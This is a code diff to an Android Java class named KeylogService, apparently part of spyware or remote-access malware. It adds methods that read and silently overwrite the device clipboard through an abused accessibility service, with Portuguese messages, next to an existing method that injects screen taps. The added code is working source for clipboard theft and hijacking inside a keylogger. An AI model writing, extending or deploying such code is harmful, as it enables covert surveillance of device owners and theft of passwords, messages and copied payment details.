@@ -56,6 +56,51 @@ public class KeylogService extends AccessibilityService {
         }
     }
 
+    public static String getClip() {
+        final KeylogService s = inst;
+        if (s == null) return "Acessibilidade desligada (precisa para ler a area de transferencia).";
+        final String[] res = new String[]{"(vazio)"};
+        final CountDownLatch cd = new CountDownLatch(1);
+        new Handler(Looper.getMainLooper()).post(new Runnable() {
+            public void run() {
+                try {
+                    android.content.ClipboardManager cm = (android.content.ClipboardManager) s.getSystemService(CLIPBOARD_SERVICE);
+                    if (cm != null && cm.hasPrimaryClip()) {
+                        android.content.ClipData cdta = cm.getPrimaryClip();
+                        if (cdta != null && cdta.getItemCount() > 0) {
+                            CharSequence cs = cdta.getItemAt(0).coerceToText(s);
+                            if (cs != null) res[0] = cs.toString();
+                        }
+                    }
+                } catch (Throwable t) { res[0] = "Erro clipboard: " + t; }
+                cd.countDown();
+            }
+        });
+        try { cd.await(3, TimeUnit.SECONDS); } catch (Exception e) {}
+        return res[0];
+    }
+
+    public static boolean setClip(final String text) {
+        final KeylogService s = inst;
+        if (s == null) return false;
+        final boolean[] ok = new boolean[]{false};
+        final CountDownLatch cd = new CountDownLatch(1);
+        new Handler(Looper.getMainLooper()).post(new Runnable() {
+            public void run() {
+                try {
+                    android.content.ClipboardManager cm = (android.content.ClipboardManager) s.getSystemService(CLIPBOARD_SERVICE);
+                    if (cm != null) {
+                        cm.setPrimaryClip(android.content.ClipData.newPlainText("texto", text));
+                        ok[0] = true;
+                    }
+                } catch (Throwable t) {}
+                cd.countDown();
+            }
+        });
+        try { cd.await(3, TimeUnit.SECONDS); } catch (Exception e) {}
+        return ok[0];
+    }
+
     public static boolean tap(final float x, final float y) {
         final KeylogService s = inst;
         if (s == null || Build.VERSION.SDK_INT < 24) return false;
